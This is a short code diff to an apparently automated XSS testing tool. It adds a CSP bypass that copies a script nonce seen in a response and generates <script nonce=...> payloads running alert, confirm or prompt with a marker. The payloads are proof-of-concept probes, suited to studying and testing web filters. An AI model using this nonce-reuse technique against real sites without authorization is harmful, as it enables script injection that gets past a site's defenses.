@@ -240,6 +240,7 @@ def hypothesize(
     facts: list[dict[str, Any]],
     kw: dict[str, bool],
     ctx: str,
+    nonce: str = "",
 ) -> list[str]:
     """Generate payload variants aimed at observed filter transforms.
 
@@ -307,6 +308,20 @@ def hypothesize(
         if entity_ctx:
             for sub in _entity_variants(needle, kw):
                 out.append(masked.replace(needle, sub, 1))
+    # Basic CSP bypass: a nonce-based script-src blocks every injected
+    # <script> lacking the attribute — steal the nonce value observed in the
+    # response (any existing <script nonce="...">) and re-emit payload tags
+    # carrying it. Only useful in HTML-bearing contexts.
+    if nonce and ctx in ("html", "attr", "comment"):
+        from .constants import MARKER_TEMPLATE
+
+        for fn in ("alert`1`", "alert(1)", "confirm(1)", "prompt`1`"):
+            base_fn = fn.split("(")[0].split("`")[0]
+            if kw.get(base_fn, True):
+                out.append(
+                    f'<script nonce="{nonce}">{fn}'
+                    f"/*{MARKER_TEMPLATE}*/</script>"
+                )
     seen: set[str] = set()
     restored: list[str] = []
     for p in out:
